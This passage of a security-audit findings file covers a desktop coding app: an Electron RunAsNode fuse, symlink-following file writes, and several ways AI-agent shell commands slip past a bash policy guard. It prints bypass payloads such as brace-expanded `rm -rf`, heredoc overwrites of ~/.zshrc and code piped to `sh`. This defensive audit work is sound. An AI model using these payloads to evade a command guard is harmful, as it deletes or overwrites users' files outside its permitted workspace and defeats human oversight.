@@ -1,0 +1,2458 @@
+[
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "apps/desktop/forge.config.ts:FuseV1Options.RunAsNode-enabled-in-release",
+    "title": "Release builds keep the RunAsNode fuse on, so any same-user process can run code as the signed Strukt binary",
+    "description": "apps/desktop/forge.config.ts sets FuseV1Options.RunAsNode to true for every build, including release builds, because the daemon is planned to run as the Electron binary with ELECTRON_RUN_AS_NODE=1 (packages/api/src/start.ts ensureDaemon). With the fuse on, any process of the same user can start the packaged Strukt executable with ELECTRON_RUN_AS_NODE=1 and an arbitrary script, and that script runs under Strukt's code-signing identity. On macOS that identity is a real boundary between same-uid processes: Keychain item ACLs created by Electron safeStorage (planned for API keys and integration secrets) and TCC privacy grants (for example folder or Full Disk Access that an IDE is likely to be granted) are bound to it. Whether this is exploitable depends on facts not present in source: signing and hardened-runtime entitlements (no osxSign config exists yet), which TCC grants the shipped app receives, and whether any identity-bound Keychain item exists. Today no code calls safeStorage and apps/desktop/src/main.ts does not yet call ensureDaemon, so there is no protected resource under this identity in the current tree.",
+    "claimed_root_cause": "The RunAsNode fuse is enabled unconditionally in the packaging config so the daemon can reuse the Electron binary as Node, which leaves the signed app executable usable as a general Node interpreter by any same-user process.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/api/src/start.ts",
+        "line": 88,
+        "scope": "ensureDaemon",
+        "description": "The daemon start path sets ELECTRON_RUN_AS_NODE=1 when the runtime is Electron; any same-uid process can set the same variable when launching the app binary."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/api/src/start.ts",
+        "line": 79,
+        "scope": "ensureDaemon",
+        "description": "spawn(execPath, [...loaderArgs(entry), entry]) runs the Electron executable as Node with a script argument, the same interface another process would use."
+      },
+      {
+        "kind": "sink",
+        "file": "apps/desktop/forge.config.ts",
+        "line": 31,
+        "scope": "FusesPlugin config",
+        "description": "[FuseV1Options.RunAsNode]: true is baked into every packaged binary, so the signed Strukt executable honors ELECTRON_RUN_AS_NODE for any caller."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "apps/desktop/forge.config.ts",
+        "line": 28,
+        "description": "Comment states the fuse stays on because the daemon runs with ELECTRON_RUN_AS_NODE; no build-type condition, unlike the inspect fuse on line 35."
+      },
+      {
+        "file": "apps/desktop/forge.config.ts",
+        "line": 10,
+        "description": "packagerConfig has no osxSign, entitlements or hardened-runtime settings, so the shipped identity and entitlements are not observable in source."
+      },
+      {
+        "file": "apps/desktop/forge.config.ts",
+        "line": 33,
+        "description": "NODE_OPTIONS and (in release) inspect arguments are disabled, so RunAsNode is the remaining same-user code-injection route into the signed binary."
+      },
+      {
+        "file": "packages/api/src/start.ts",
+        "line": 70,
+        "description": "ensureDaemon is the only consumer of the fuse; apps/desktop/src/main.ts does not call it yet, and no code in apps or packages calls safeStorage yet."
+      }
+    ],
+    "blockers": [
+      "Release signing and hardened-runtime entitlements are not in source (no osxSign or entitlements file), so it is unknown whether the shipped binary carries a stable Developer ID identity that Keychain ACLs and TCC would bind to.",
+      "No identity-bound protected resource exists in the current tree: safeStorage is not called anywhere and the plan only says secrets will move to the Keychain (plan line 727), so a concrete disclosure cannot be demonstrated.",
+      "Which TCC grants the shipped app obtains (Documents, Desktop, removable volumes, Full Disk Access, Automation) is a runtime and user-consent fact that cannot be observed from source or in the audit sandbox."
+    ],
+    "validation_plan": {
+      "local": "Build a signed, notarization-equivalent release with the planned osxSign settings on a test Mac with a dummy user. Have the app store a dummy secret via safeStorage and grant it access to a dummy folder in ~/Documents. From Terminal as the same user run: ELECTRON_RUN_AS_NODE=1 /Applications/Strukt.app/Contents/MacOS/Strukt -e \"console.log(require('fs').readdirSync(process.env.HOME + '/Documents/dummy'))\" (also launched via a LaunchAgent so Strukt is its own responsible process), and check whether the dummy folder listing or the 'Strukt Safe Storage' Keychain item is reachable without a prompt that a plain Terminal-launched node would get. Repeat with the fuse off and the daemon started from a separate signed helper to confirm the fix closes it.",
+      "deployment": "Owner checks the release pipeline: run `npx @electron/fuses read --app /Applications/Strukt.app` on a shipped build to confirm RunAsNode state, `codesign -d --entitlements - /Applications/Strukt.app` for hardened runtime and entitlements, and list which TCC services the app requests in its Info.plist usage strings."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "core/spaces/create.ts:setUpSpace:writes-through-worktree-symlinks",
+    "title": "Space setup writes the brief and clones node_modules through symlinks committed in the base branch",
+    "description": "setUpSpace creates a git worktree from a base branch (repository-controlled content) and then writes into it with plain path.join paths. If the base branch commits `.strukt` as a symlink to a directory outside the space, mkdir(recursive) accepts the existing symlink and writeFile puts `brief.md` (the user's brief) in the outside directory. If a dependency folder's parent (for example `apps`) is a committed symlink, the clone destination `<worktree>/apps/web/node_modules` is lexically inside the space but resolves outside it, and the clone is created there. lockHash also reads lockfiles through symlinks, so the clone decision can be driven by a file outside the worktree. This is a separate sink from copyFilesIntoSpace (fixing files.ts does not fix it), with the same underlying assumption that the new worktree is a trusted directory tree. setUpSpace has no production caller yet (plan D3.4).",
+    "root_cause": "setUpSpace builds write destinations inside the freshly checked-out worktree with path.join and uses mkdir(recursive), writeFile, existsSync and the clone dependency without refusing or resolving symlinked components, although every component under the worktree comes from the base branch.",
+    "intended_behavior": "Every file or folder setUpSpace creates must land inside the space's worktree after symlink resolution; a symlinked `.strukt`, dependency folder or lockfile from the branch must be refused or replaced, never followed.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 87,
+        "scope": "setUpSpace",
+        "description": "addWorktree checks out the base branch, materializing committed symlinks (mode 120000 entries, created as symlinks when core.symlinks is true, the macOS default) at the contributor's chosen paths."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 93,
+        "scope": "setUpSpace / lockHash",
+        "description": "lockHash(worktreePath) uses existsSync and readFile (lines 56-58), which follow a symlinked lockfile with no size bound."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 99,
+        "scope": "setUpSpace",
+        "description": "deps.clone(src, dst) with dst = path.join(worktreePath, dir, 'node_modules') (line 97); a symlinked parent component sends the clone outside the worktree. The native clonefile uses CLONE_NOFOLLOW, which covers only the src leaf."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 118,
+        "scope": "setUpSpace",
+        "description": "mkdir(.strukt, recursive) on line 116 accepts an existing symlink to a directory, then writeFile(path.join(notes, 'brief.md')) writes the brief into the symlink target."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 115,
+        "description": "notes = path.join(worktreePath, '.strukt') with no lstat or realpath check."
+      },
+      {
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 98,
+        "description": "existsSync(dst) follows symlinks; a dangling or missing target passes the check and the clone proceeds to the resolved outside path."
+      },
+      {
+        "file": "packages/native-darwin/native/addon.c",
+        "line": 56,
+        "description": "clonefile(src, dst, CLONE_NOFOLLOW): the flag only stops following a symlink at src; dst parent components are resolved normally."
+      },
+      {
+        "file": "packages/git/src/worktree.ts",
+        "line": 58,
+        "description": "git worktree add -b <branch> -- <path> <base>: checks out the base tree as is, including committed symlinks."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "data_state",
+        "description": "The base branch the space starts from (for example origin/main after the fetch on line 82) contains a contributor-committed symlink at `.strukt`, or at a parent of a configured dependency folder, pointing outside the space."
+      },
+      {
+        "kind": "user_interaction",
+        "description": "The user creates a space from that branch; for the brief sink the space has a brief, for the clone sink the lockfiles match and the project lists a nested dependency folder."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "setUpSpace has no production caller yet (D3.4); the harness calls it directly with git stubbed by a loader hook that materializes the committed tree, and with an injected clone that creates the destination folder."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A contributor who can push to a branch the user starts spaces from commits symlinks; they do not control the brief text or the node_modules content.",
+      "payloads": [
+        "committed symlink: .strukt -> <outside>",
+        "committed symlink: apps -> <outside> with dependencyDirs ['apps/web']",
+        "committed symlink: pnpm-lock.yaml -> <outside>/lockcopy"
+      ],
+      "instructions": [
+        "Use the harness at docs/security/audit-2026-11/agents/v-spaces-desktop/artifacts/harness.mts with hooks.mjs and git-stub.mjs (the stub replaces @strukt/git and creates the worktree with the listed symlinks; outside is a scratch fixture folder).",
+        "Case 2a: call setUpSpace({repoRoot: main, spacesRoot, title: 'Demo', base: 'main', brief: 'dummy brief 2a\\n'}) with the worktree containing .strukt -> outside; check outside/brief.md.",
+        "Case 2b: identical pnpm-lock.yaml in main and worktree, main/apps/web/node_modules present, worktree apps -> outside, dependencyDirs ['apps/web']; record the clone destination and check outside/web/node_modules.",
+        "Case 2c: worktree pnpm-lock.yaml is a symlink to an outside copy of the main lockfile; check that dependencies are reported as cloned.",
+        "Results are in docs/security/audit-2026-11/agents/v-spaces-desktop/artifacts/result.json."
+      ],
+      "observed_result": "2a: outside/brief.md was created with 'dummy brief 2a' and <worktree>/.strukt remained a symlink. 2b: clone was called with dst fx/2b/spaces/feat-dep-*/apps/web/node_modules and outside/web/node_modules now exists. 2c: lockHash followed the symlinked lockfile and setUpSpace reported dependencies 'cloned'. The real native clone was not exercised; the clone result is shown through the injected dependency and the destination path it received."
+    },
+    "remediation": {
+      "strategy": "Before writing anything in the new worktree, refuse symlinks on the paths setUpSpace uses: lstat each component of `.strukt`, of every `<dir>/node_modules` destination and of the lockfiles relative to the worktree root, and fail (or delete and recreate `.strukt` as a real directory) when any is a symlink or resolves outside realpath(worktreePath). Read lockfiles only when lstat says they are regular files, with a size cap. Share one no-follow resolver with copyFilesIntoSpace and add regression tests with committed-style symlinks for each case.",
+      "code_changes": [
+        {
+          "file_name": "packages/core/src/spaces/create.ts",
+          "fixed_code": "// Resolve a path under the worktree, refusing any symlinked component.\nasync function realInside(root: string, rel: string): Promise<string> {\n  const base = await realpath(root);\n  let cur = base;\n  for (const part of path.normalize(rel).split(path.sep).filter((p) => p && p !== '.')) {\n    if (part === '..') throw new Error(`Path leaves the space: ${rel}`);\n    cur = path.join(cur, part);\n    const info = await lstat(cur).catch(() => null);\n    if (info?.isSymbolicLink()) throw new Error(`Refusing symlink in the space: ${rel}`);\n  }\n  return cur;\n}\n// lockHash: const file = await realInside(dir, f); const info = await lstat(file).catch(() => null);\n//   if (info?.isFile() && info.size < 64 * 1024 * 1024) return hash(await readFile(file));\n// dependencies: const dst = await realInside(worktreePath, path.join(dir, 'node_modules'));\n// notes: const notes = await realInside(worktreePath, '.strukt'); await mkdir(notes, { recursive: true });"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Needs a malicious committer on the base branch, a user who creates a space from it, and a production caller of setUpSpace, which does not exist yet."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "The contributor chooses the directory but not the content: the user's brief lands as brief.md, and a copy of the user's node_modules is created, in an outside folder. No code execution or secret disclosure was shown."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "medium",
+      "reason": "Reproduced against the real setUpSpace with git stubbed to materialize symlinks; git's symlink checkout and the native clonefile's dst resolution follow documented OS and git behavior but were not run in the sandbox."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "core/spaces/files.ts:copyFilesIntoSpace:follows-symlinked-path-components",
+    "title": "Copying untracked files into a space follows symlinks from the branch and writes outside the space",
+    "description": "copyFilesIntoSpace copies the user's untracked files (for example .env) from the main checkout into a new space worktree checked out from the base branch. insideRoot only checks the path lexically, and lstat only checks that the source leaf is a regular file. mkdir(recursive), writeFile and copyFile then follow symlinks at every destination component, including the leaf. A contributor who commits `.env` as a symlink to an outside file, or a parent folder such as `conf` as a symlink to an outside folder, on the base branch makes Strukt overwrite or create that outside file with the user's own file content. The main checkout still has the real untracked file when the space is started from a newer base (for example origin/main after fetch), so the source check passes. A symlinked source parent is also followed, pulling an outside file into the space. The doc comment says symlinks are not followed, and the existing test covers only a symlinked source leaf.",
+    "root_cause": "Containment is enforced only on the lexical path (insideRoot) and on the source leaf's type; the destination path under the worktree, whose components come from the base branch, is opened with symlink-following calls.",
+    "intended_behavior": "Each listed file must be read from a regular file inside the main checkout and written to a new regular file inside the space's worktree, with no symlink followed at any component on either side, as the doc comment promises.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/core/src/spaces/create.ts",
+        "line": 107,
+        "scope": "setUpSpace",
+        "description": "After addWorktree checks out the base branch (line 87), setUpSpace copies input.filesToCopy from repoRoot into worktreePath."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/core/src/spaces/files.ts",
+        "line": 33,
+        "scope": "copyFilesIntoSpace",
+        "description": "dst = insideRoot(toRoot, rel): insideRoot (lines 6-11) uses path.resolve and a prefix check only, never lstat or realpath."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/core/src/spaces/files.ts",
+        "line": 34,
+        "scope": "copyFilesIntoSpace",
+        "description": "lstat(src) checks only the source leaf; source parents and the whole destination path are unchecked."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/core/src/spaces/files.ts",
+        "line": 44,
+        "scope": "copyFilesIntoSpace",
+        "description": "writeFile(dst, text) for env files follows a symlinked leaf or parent; mkdir(dirname(dst), recursive) on line 39 accepts a symlinked parent."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/core/src/spaces/files.ts",
+        "line": 46,
+        "scope": "copyFilesIntoSpace",
+        "description": "copyFile(src, dst) for other files follows a symlinked destination parent or leaf."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/core/src/spaces/files.ts",
+        "line": 21,
+        "description": "Doc comment promises 'Symlinks are not followed.'"
+      },
+      {
+        "file": "packages/core/test/core.test.ts",
+        "line": 120,
+        "description": "The only symlink test makes main/.env a symlink (source leaf), which lstat catches; no destination or parent symlink is tested."
+      },
+      {
+        "file": "packages/db/src/schema.ts",
+        "line": 103,
+        "description": "filesToCopy is a per-project setting; with configLocation 'repo' (line 110) the list itself may come from committed config, otherwise the user sets it."
+      },
+      {
+        "file": "packages/git/src/worktree.ts",
+        "line": 58,
+        "description": "The worktree is a plain checkout of the base tree, so committed symlinks exist at the destination paths before the copy runs."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "data_state",
+        "description": "The base branch contains a contributor-committed symlink at a listed path (e.g. `.env`) or at one of its parent folders, pointing outside the space, while the user's main checkout still has the real untracked file (e.g. space started from origin/main after fetch, before the user pulls)."
+      },
+      {
+        "kind": "user_interaction",
+        "description": "The project lists the file in filesToCopy and the user creates a space from that branch."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "setUpSpace has no production caller yet (D3.4); the harness calls copyFilesIntoSpace directly with a fixture worktree that already holds the symlinks git would check out."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A contributor who can push to a branch the user starts spaces from; they choose symlink targets but not the copied content, which is the user's own file.",
+      "payloads": [
+        "space/.env -> <outside>/victim.txt",
+        "space/conf -> <outside> with filesToCopy ['conf/local.json']",
+        "main/secrets -> <outside> with filesToCopy ['secrets/.env']"
+      ],
+      "instructions": [
+        "Use docs/security/audit-2026-11/agents/v-spaces-desktop/artifacts/harness.mts; all fixtures (main, space, outside) are folders in the agent scratch.",
+        "Case 1a: main/.env = 'TOKEN=dummy-1a\\nPORT=3000\\n'; outside/victim.txt = 'ORIGINAL\\n'; space/.env symlink to it; call copyFilesIntoSpace(main, space, ['.env'], 56000).",
+        "Case 1b: main/conf/local.json = '{\"k\":\"dummy-1b\"}'; space/conf symlink to outside; call with ['conf/local.json'].",
+        "Case 1c: outside/.env = 'OUTSIDE=dummy-1c\\n'; main/secrets symlink to outside; call with ['secrets/.env'].",
+        "Case 1d (control): main/.env symlink to an outside file; call with ['.env'].",
+        "Results are in docs/security/audit-2026-11/agents/v-spaces-desktop/artifacts/result.json."
+      ],
+      "observed_result": "1a: copied ['.env'] and outside/victim.txt now reads 'TOKEN=dummy-1a\\nPORT=56000\\n'. 1b: copied ['conf/local.json'] and outside/local.json was created. 1c: copied ['secrets/.env'] and the space received 'OUTSIDE=dummy-1c'. 1d: the source-leaf symlink was reported missing, so only the source leaf is protected."
+    },
+    "remediation": {
+      "strategy": "Enforce no-follow on both sides at the point of copy: walk every component of rel under realpath(fromRoot) and realpath(toRoot) with lstat and refuse any symlink; require the source leaf to be a regular file; if a destination leaf exists and is a symlink, refuse (or unlink it) and create the destination exclusively with O_CREAT|O_EXCL|O_NOFOLLOW (fs.open flags 'wx' after the lstat walk, or constants.O_NOFOLLOW). Add regression tests for a destination leaf symlink, a destination parent symlink and a source parent symlink.",
+      "code_changes": [
+        {
+          "file_name": "packages/core/src/spaces/files.ts",
+          "fixed_code": "import { constants } from 'node:fs';\nimport { copyFile, lstat, mkdir, open, readFile, realpath, unlink } from 'node:fs/promises';\n\n/** Resolves `rel` inside `root` and refuses any symlinked component. */\nexport async function realInside(root: string, rel: string): Promise<string> {\n  const base = await realpath(root);\n  const full = insideRoot(base, rel);\n  let cur = base;\n  for (const part of path.relative(base, full).split(path.sep)) {\n    cur = path.join(cur, part);\n    const info = await lstat(cur).catch(() => null);\n    if (info?.isSymbolicLink()) throw new Error(`Refusing symlink: ${rel}`);\n  }\n  return full;\n}\n\n// in copyFilesIntoSpace:\n//   const src = await realInside(fromRoot, rel); const dst = await realInside(toRoot, rel);\n//   ... mkdir(path.dirname(dst), { recursive: true }); then re-check with realInside(toRoot, rel)\n//   const fh = await open(dst, constants.O_WRONLY | constants.O_CREAT | constants.O_TRUNC | constants.O_NOFOLLOW, 0o600);\n//   await fh.writeFile(text or await readFile(src)); await fh.close();"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Needs a malicious committer on the base branch, a matching filesToCopy entry, a main checkout that still has the real file, and a production caller of setUpSpace, which does not exist yet (D3.4)."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Defeats the stated no-symlink control: an outside file of the contributor's choice is overwritten or created with the user's untracked file content (typically secrets in .env), which can destroy user data or place secrets where the contributor can later collect them; the content itself is not attacker-controlled, so no code execution was shown."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced directly against the real copyFilesIntoSpace in the sandbox with dummy fixtures; the only modeled step is git checking out committed symlinks, which is standard git behavior with core.symlinks on macOS."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/bash/brace-expansion-treated-literal",
+    "title": "Brace expansion in arguments is treated as a literal path, hiding write targets outside the space",
+    "description": "tree-sitter-bash parses `{/Users/me/proj,x}` as a concatenation of plain words, and literal() joins them into the single string \"{/Users/me/proj,x}\". writableTarget resolves that against spaceRoot to /w/space/{/Users/me/proj,x}, which is inside the space, so `rm -rf {/Users/me/proj,x}` is allowed although bash expands it to `rm -rf /Users/me/proj x`. Unquoted glob characters (`?`, `*`, `[`) are kept literally in the same way.",
+    "root_cause": "literal() in bash.ts returns unquoted words and concatenations verbatim and never models shell word expansion (brace expansion, pathname globbing), so the policy checks a string bash will never pass to the command.",
+    "intended_behavior": "Plan s-policy refuses writes outside the space; a word whose value bash changes by expansion must either be expanded before checking or be treated as built at runtime (undefined), which already leads to an obfuscation deny for write commands.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 63,
+        "scope": "literal",
+        "description": "The concatenation `{` + `/Users/me/proj,x` + `}` is joined into one literal string; the word branch at line 54 likewise keeps `?`/`*` unchanged."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 214,
+        "scope": "checkBash",
+        "description": "WRITE_COMMANDS.rm returns the joined string as a write target."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 57,
+        "scope": "writableTarget",
+        "description": "path.resolve(spaceRoot, \"{/Users/me/proj,x}\") lands inside /w/space and is allowed at line 71."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 63,
+        "description": "concatenation case joins child literals without considering brace syntax."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 71,
+        "description": "Inside-space targets return ALLOW."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 558,
+        "description": "Refused: writes outside the space."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      },
+      {
+        "kind": "environmental_dependency",
+        "description": "The agent shell is bash or zsh with brace expansion enabled (the default for both)."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent in a space wants to delete a folder outside the worktree that the plain `rm -rf /Users/me/proj` form is refused for.",
+      "payloads": ["rm -rf {/Users/me/proj,x}", "rm -rf /Users/me/proj"],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "Compare group c11_brace with the control `rm -rf /Users/me/proj`; the parse dump `brace` shows args [\"-rf\",\"{/Users/me/proj,x}\"].",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "`rm -rf {/Users/me/proj,x}` -> allow; control `rm -rf /Users/me/proj` -> deny (writes-outside). In bash the first expands to `rm -rf /Users/me/proj x`."
+    },
+    "remediation": {
+      "strategy": "Treat any unquoted word containing brace or glob metacharacters as runtime-built in literal(), so write commands fall into the existing obfuscation deny; optionally expand simple brace lists and check each alternative.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/bash.ts",
+          "fixed_code": "    case 'word':\n    case 'number':\n    case 'command_name': {\n      if (node.namedChildCount && node.type === 'command_name') return literal(node.namedChild(0));\n      if (node.type === 'word' && /(^|[^\\\\])[{*?[]/.test(node.text)) return undefined; // expanded by the shell\n      return unescape(node.text);\n    }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Deletion or overwrite of user files outside the worktree (same uid), the exact action the writes-outside rule exists to stop."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced in the sandbox with a paired deny control; bash brace-expansion semantics are standard."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/bash/heredoc-redirect-missed",
+    "title": "An output redirect written after a heredoc start is not seen as a write",
+    "description": "For `cat <<'E' > /Users/me/.zshrc` tree-sitter-bash nests the `> /Users/me/.zshrc` file_redirect inside the heredoc_redirect node. walk() only collects file_redirect nodes that are direct children of a command or redirected_statement, so the write is dropped and the script is allowed. The equivalent `cat > /Users/me/.zshrc <<'E'` is denied.",
+    "root_cause": "walk() in bash.ts collects redirects only from direct children of command/redirected_statement (lines 86 and 119) and never from file_redirect nodes nested in heredoc_redirect.",
+    "intended_behavior": "Every output redirection anywhere in the script is a write target checked against the space (plan s-policy: writes outside the space refused).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 117,
+        "scope": "walk",
+        "description": "redirected_statement branch collects only direct file_redirect children; here the only direct redirect child is heredoc_redirect."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 124,
+        "scope": "walk",
+        "description": "Recursion reaches the nested file_redirect, but walk() has no branch for that node type, so nothing is recorded."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 210,
+        "scope": "checkBash",
+        "description": "cmd.writes is empty, so no write target is checked and the script is allowed."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "packages/policy/src/bash.ts",
+        "line": 119,
+        "description": "Only `c?.type === 'file_redirect'` children of redirected_statement are collected."
+      },
+      {
+        "file": "packages/policy/src/rules.ts",
+        "line": 210,
+        "description": "Write targets come only from cmd.writes plus listed commands."
+      },
+      {
+        "file": "docs/plan/strukt-build-plan.html",
+        "line": 558,
+        "description": "Refused: writes outside the space."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "authorization_role",
+        "description": "The script is chosen by an AI agent running in a space (lower trust than the user, possibly steered by prompt injection from repo or ticket content)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "The guard is not yet wired into an agent hook (plan D7.2); today the effect is a wrong allow decision from the library contract that the hook will rely on."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An agent wants to overwrite a shell startup file in the user home, which `echo x > /Users/me/.zshrc` is refused for.",
+      "payloads": ["cat <<'E' > /Users/me/.zshrc\nevil\nE", "cat > /Users/me/.zshrc <<'E'\nevil\nE"],
+      "instructions": [
+        "Run agents/v-policy-fs/artifacts/harness.mts with the target's tsx loader inside the audit sandbox; it calls await initBash() and then checkBash(script, ctx) with ctx { mode: 'space', spaceRoot: '/w/space', branch: 'feat-x', struktHome: '/h/strukt', checksPassed: true, home: '/Users/me' } (mode varied where stated). Nothing is executed as bash.",
+        "See group c10_heredoc; the tree dump shows (redirected_statement (command) redirect: (heredoc_redirect ... redirect: (file_redirect destination: (word)) ...)).",
+        "Recorded output: agents/v-policy-fs/artifacts/results.json."
+      ],
+      "observed_result": "`cat <<'E' > /Users/me/.zshrc` -> allow; `cat > /Users/me/.zshrc <<'E'` -> deny (writes-outside). In bash both write the heredoc body to /Users/me/.zshrc."
+    },
+    "remediation": {
+      "strategy": "Collect file_redirect nodes at any depth below a command or redirected_statement (including inside heredoc_redirect), and add a regression test for the heredoc-first ordering.",
+      "code_changes": [
+        {
+          "file_name": "packages/policy/src/bash.ts",
+          "fixed_code": "  } else if (node.type === 'redirected_statement') {\n    const writes: (string | undefined)[] = [];\n    for (const c of node.namedChildren) {\n      if (c?.type === 'file_redirect') collectRedirect(c, writes);\n      else if (c?.type === 'heredoc_redirect')\n        for (const r of c.namedChildren) if (r?.type === 'file_redirect') collectRedirect(r, writes);\n    }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Not reachable by a live agent until the D7.2 hook lands; once wired, the bypass is a one-line command any agent could produce, including unintentionally."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Arbitrary content written to a file outside the space such as ~/.zshrc (persistence as the user), but confined to files the same uid can already write."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Reproduced with a paired deny control and the parse tree confirms the nesting."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "policy/bash/shell-stdin-code-unchecked",
+    "title": "Code fed to a shell through stdin, a herestring, process substitution, `source` or `bash -c --` is never checked",
+    "description": "When a shell is called without a literal `-c` string, walk() only appends a '<stdin>' marker to its args (bash.ts:101-104) and does not set opaque; nothing in rules.ts reads that marker. So `echo \"rm -rf /Users/me/proj\" | sh`, `bash <<< \"rm -rf /Users/me/proj\"` (herestring becomes an undefined arg and skips even the marker), `bash <(echo ...)`, and writing a file then `source`-ing it are allowed. `bash -c -- \"rm -rf /Users/me/proj\"` is allowed because the code taken after -c is `--`. The obfuscated() raw scan only fires when a listed decoder is also present, so a decoder outside the list (e.g. perl MIME::Base64) feeding `| sh` also passes.",
+    "root_cause": "Shell invocations that read code from stdin, a file or a herestring are marked with a '<stdin>' placeholder instead of being treated as unverifiable (opaque), and the -c handling takes args[i+1] literally without skipping `--`.",
+    "intended_behavior": "Plan s-policy says every simple command is found, including bash -c, and runtime-built code is refused (Obfuscation). Code a shell will execute must be parsed and checked, or refused as opaque when it can't be.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "packages/policy/src/rules.ts",
+        "line": 193,
+        "scope": "checkBash",
+        "description": "Library entry that decides whether an AI agent may run a bash script; the planned PreToolUse hook (D7.2) will call it with agent-chosen text."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 93,
+        "scope": "walk",
+        "description": "Shell detected by basename (bash, sh, zsh, dash, ksh)."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 98,
+        "scope": "walk",
+        "description": "Code is args[i+1] after -c; for `bash -c -- \"...\"` this is the literal `--`, so the real command string is never parsed."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/bash.ts",
+        "line": 101,
+        "scope": "walk",
+        "description": "No -c: a '<stdin>' arg is pushed (only when all args are flags) and opaque stays false."
+      },
+      {
+        "kind": "propagation",
+        "file": "packages/policy/src/rules.ts",
+        "line": 189,
+        "scope": "obfuscated",
+        "description": "Pipe-to-shell is denied only when one of a fixed list of decoders also appears."
+      },
+      {
+        "kind": "sink",
+        "file": "packages/policy/src/rules.ts",
+        "line": 258,
+        "scope": "checkBash",
+        "description": "No rule matches `sh <stdin>` or `bash`, so the script is allowed."
+      }
